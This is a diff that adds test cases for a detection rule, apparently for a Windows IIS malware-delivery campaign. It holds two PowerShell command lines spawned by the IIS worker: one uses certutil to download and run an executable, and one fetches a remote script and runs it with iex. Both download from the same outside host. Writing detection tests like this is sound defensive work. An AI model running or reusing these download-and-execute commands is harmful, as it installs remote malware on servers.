@@ -1,0 +1,14 @@
+rule: tdgates-operator-server-c2-rotations-and-shared-nemesiis-sources-windows-iis-delivery.yml
+cases:
+  - name: Paladin Loader EXE delivery command started by the IIS worker
+    expect: true
+    event:
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      ParentImage: C:\Windows\System32\inetsrv\w3wp.exe
+      CommandLine: powershell -c sl $env:ProgramData;certutil -urlcache -split -f http://xnetserv.com/Svc.exe Svc.exe;ii Svc.exe
+  - name: Paladin Loader stager command started by the IIS worker
+    expect: true
+    event:
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      ParentImage: C:\Windows\System32\inetsrv\w3wp.exe
+      CommandLine: powershell -c iex([Text.Encoding]::UTF8.GetString((iwr http://xnetserv.com/servd.ps1 -UseB).Content))
